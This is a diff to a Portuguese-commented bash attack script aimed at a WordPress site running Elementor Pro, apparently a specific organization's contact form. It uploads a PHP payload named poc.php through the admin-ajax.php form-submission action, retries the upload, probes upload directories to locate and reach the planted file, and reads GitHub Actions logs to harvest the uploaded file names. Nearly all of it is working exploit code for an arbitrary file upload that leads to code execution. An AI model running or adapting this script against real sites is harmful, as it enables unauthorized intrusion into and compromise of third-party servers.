@@ -170,22 +170,23 @@ probe "el-form-sub-export" "$BASE/wp-json/elementor/v1/form-submissions/export"
 head -c 300 "$LAST" 2>/dev/null | tr '\n' ' ' | tee -a "$LOG"; echo
 
 # ---------- 9) nomes citados em runs anteriores do rvg-sweep (log via API) ----------
-if [[ -n "${GITHUB_TOKEN:-}" && -n "${GITHUB_REPOSITORY:-}" ]]; then
-  API="${GITHUB_API_URL:-https://api.github.com}"
-  gh(){ curl -sL --max-time 20 -H "Authorization: Bearer $GITHUB_TOKEN" -H "Accept: application/vnd.github+json" "$1" 2>/dev/null; }
-  gh "$API/repos/$GITHUB_REPOSITORY/actions/workflows/rvg-sweep.yml/runs?per_page=3" > "$OUT/sweep_runs.json" 2>/dev/null || true
-  srun="$(jq -r '.workflow_runs[0].id // empty' "$OUT/sweep_runs.json" 2>/dev/null)"
-  say "-- sec9: runs api bytes=$(wc -c < "$OUT/sweep_runs.json" 2>/dev/null | tr -d ' ') srun='$srun' head=$(head -c 120 "$OUT/sweep_runs.json" 2>/dev/null | tr '\n' ' ')"
-  if [[ -n "$srun" ]]; then
-    gh "$API/repos/$GITHUB_REPOSITORY/actions/runs/$srun/jobs" > "$OUT/sweep_jobs.json" 2>/dev/null || true
-    sjid="$(jq -r '.jobs[0].id // empty' "$OUT/sweep_jobs.json" 2>/dev/null)"
-    say "-- sec9: jobs api srun=$srun sjid='$sjid'"
-    if [[ -n "$sjid" ]]; then
-      gh "$API/repos/$GITHUB_REPOSITORY/actions/jobs/$sjid/logs" > "$OUT/sweep.log.gh" 2>/dev/null || true
-      grep -oE 'forms/[0-9a-f]{8,16}\.php' "$OUT/sweep.log.gh" 2>/dev/null | sed 's|forms/||' | sort -u | head -30 > "$OUT/sweeplog.forms" || true
-      say "-- log rvg-sweep run#$srun: $(wc -c < "$OUT/sweep.log.gh" 2>/dev/null | tr -d ' ') bytes; nomes forms/*.php citados: $(wc -l < "$OUT/sweeplog.forms" 2>/dev/null | tr -d ' ')"
-      head -20 "$OUT/sweeplog.forms" | tee -a "$LOG" || true
-    fi
+say "-- sec9 env: token_set='${GITHUB_TOKEN:+yes}' repo='${GITHUB_REPOSITORY:-}' api='${GITHUB_API_URL:-}'"
+API="${GITHUB_API_URL:-https://api.github.com}"
+REPO="${GITHUB_REPOSITORY:-iratusnet/rvg-poc}"
+TOK="${GITHUB_TOKEN:-}"
+gh(){ curl -sL --max-time 20 -H "Authorization: Bearer $TOK" -H "Accept: application/vnd.github+json" "$1" 2>/dev/null; }
+gh "$API/repos/$REPO/actions/workflows/rvg-sweep.yml/runs?per_page=3" > "$OUT/sweep_runs.json" 2>/dev/null || true
+srun="$(jq -r '.workflow_runs[0].id // empty' "$OUT/sweep_runs.json" 2>/dev/null)"
+say "-- sec9: runs api bytes=$(wc -c < "$OUT/sweep_runs.json" 2>/dev/null | tr -d ' ') srun='$srun' head=$(head -c 160 "$OUT/sweep_runs.json" 2>/dev/null | tr '\n' ' ')"
+if [[ -n "$srun" ]]; then
+  gh "$API/repos/$REPO/actions/runs/$srun/jobs" > "$OUT/sweep_jobs.json" 2>/dev/null || true
+  sjid="$(jq -r '.jobs[0].id // empty' "$OUT/sweep_jobs.json" 2>/dev/null)"
+  say "-- sec9: jobs api srun=$srun sjid='$sjid'"
+  if [[ -n "$sjid" ]]; then
+    gh "$API/repos/$REPO/actions/jobs/$sjid/logs" > "$OUT/sweep.log.gh" 2>/dev/null || true
+    grep -oE 'forms/[0-9a-f]{8,16}\.php' "$OUT/sweep.log.gh" 2>/dev/null | sed 's|forms/||' | sort -u | head -30 > "$OUT/sweeplog.forms" || true
+    say "-- log rvg-sweep run#$srun: $(wc -c < "$OUT/sweep.log.gh" 2>/dev/null | tr -d ' ') bytes; nomes forms/*.php citados: $(wc -l < "$OUT/sweeplog.forms" 2>/dev/null | tr -d ' ')"
+    head -20 "$OUT/sweeplog.forms" | tee -a "$LOG" || true
   fi
 fi
 
@@ -203,6 +204,7 @@ probe "poc-space-slash" "$FORMS"'poc.php%20/'
 poc_names "$LAST" "space"
 probe "formfiles-poc" "$BASE/wp-content/uploads/elementor/form_files/poc.php/"
 poc_names "$LAST" "ff"
+probe "forms-index-php" "$FORMS"'index.php/'
 probe "media-search-poc" "$BASE/wp-json/wp/v2/media?per_page=100&search=poc"
 media_report "media-search-poc"
 
@@ -215,16 +217,21 @@ echo "scandir(".count($files)."):\n";
 foreach ($files as $f) { echo "  ".$f."\n"; }
 PEOF
 then
-  acode="$(curl -s --max-time 60 -A "$UA" -o "$OUT/ajax_resp.txt" -w '%{http_code} %{size_download}' -X POST "$BASE/wp-admin/admin-ajax.php" \
-    -F action=elementor_pro_forms_send_form -F post_id=47 -F form_id=29ea748 -F queried_id=47 \
-    -F "referer_title=Contato - Rota Verde Goias" \
-    -F "form_fields[name]=Round3" -F "form_fields[email]=r3@example.com" \
-    -F "form_fields[message]=Round3 probe." \
-    -F "form_fields[assunto_ouvidoria]=Elogio" -F "form_fields[tipo_pessoa]=Pessoa fisica" \
-    -F "form_fields[field_1c798fe]=12.345.678/0001-90" -F "form_fields[field_9860879]=12.345.678/0001-90" \
-    -F "form_fields[field_15bd7d3]=62-99999-9999" \
-    -F "form_fields[field_57eeea8][]=@$OUT/payload.php;filename=poc.php" 2>/dev/null)" || acode="ERR"
-  say "== [AJAX-POST] admin-ajax.php elementor_pro_forms_send_form => $acode"
+  acode="ERR"
+  for attempt in 1 2 3; do
+    acode="$(curl -s --max-time 60 -A "$UA" -o "$OUT/ajax_resp.txt" -w '%{http_code} %{size_download}' -X POST "$BASE/wp-admin/admin-ajax.php" \
+      -F action=elementor_pro_forms_send_form -F post_id=47 -F form_id=29ea748 -F queried_id=47 \
+      -F "referer_title=Contato - Rota Verde Goias" \
+      -F "form_fields[name]=Round5" -F "form_fields[email]=r5@example.com" \
+      -F "form_fields[message]=Round5 probe." \
+      -F "form_fields[assunto_ouvidoria]=Elogio" -F "form_fields[tipo_pessoa]=Pessoa fisica" \
+      -F "form_fields[field_1c798fe]=12.345.678/0001-90" -F "form_fields[field_9860879]=12.345.678/0001-90" \
+      -F "form_fields[field_15bd7d3]=62-99999-9999" \
+      -F "form_fields[field_57eeea8][]=@$OUT/payload.php;filename=poc.php" 2>/dev/null)" || acode="ERR"
+    say "== [AJAX-POST try$attempt] admin-ajax.php elementor_pro_forms_send_form => $acode"
+    [[ "${acode%% *}" == "200" ]] && break
+    sleep 4
+  done
   head -c 600 "$OUT/ajax_resp.txt" 2>/dev/null | tr '\n' ' ' | tee -a "$LOG"; echo
   grep -oE '[0-9a-f]{8,16}\.php' "$OUT/ajax_resp.txt" 2>/dev/null | sort -u | head -20 | tee -a "$LOG" || true
   grep -oiE "[^\"' <>]*\.php[^\"' <>]*" "$OUT/ajax_resp.txt" 2>/dev/null | sort -u | head -10 | tee -a "$LOG" || true
